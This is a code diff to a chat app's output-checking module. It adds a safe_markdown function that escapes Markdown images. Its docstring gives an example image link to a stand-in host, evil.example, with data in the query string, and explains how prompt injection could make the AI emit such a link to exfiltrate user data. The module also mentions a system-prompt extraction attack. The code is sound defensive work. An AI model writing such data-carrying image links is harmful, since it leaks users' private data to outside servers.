@@ -13,6 +13,10 @@ After (check_output):
 - the answer does not repeat our system prompt (a "show me your instructions"
   attack that worked).
 
+When showing (safe_markdown):
+- no Markdown images, so no text in the chat can make the browser load an
+  outside address by itself.
+
 Used by both interfaces: app.py and chat.py.
 """
 
@@ -117,6 +121,24 @@ def _secret_lines(system_prompt_text):
 def leaks_system_prompt(answer, system_prompt_text):
     normalized = _normalize(answer)
     return any(line in normalized for line in _secret_lines(system_prompt_text))
+
+
+def safe_markdown(text):
+    """Text that is safe to show with st.markdown: no images.
+
+    Markdown like ![x](https://evil.example/t.png?data=...) makes the browser
+    load that address by itself, without a click. If a prompt injection ever
+    got the AI to write such an image, it could send the user's data to an
+    outside server. So every text in the chat (the user's, the AI's, cards,
+    notifications) goes through here before it is shown.
+
+    "![" is the start of every Markdown image (![alt](url) and ![alt][ref]).
+    We escape it to "!\\[", so the text is shown as typed and nothing loads.
+    Links stay links: they load nothing until the user clicks, and Streamlit
+    already turns javascript: links into "#". HTML (<img>) is not rendered by
+    st.markdown at all.
+    """
+    return (text or "").replace("![", "!\\[")
 
 
 def check_output(answer, system_prompt_text=None):
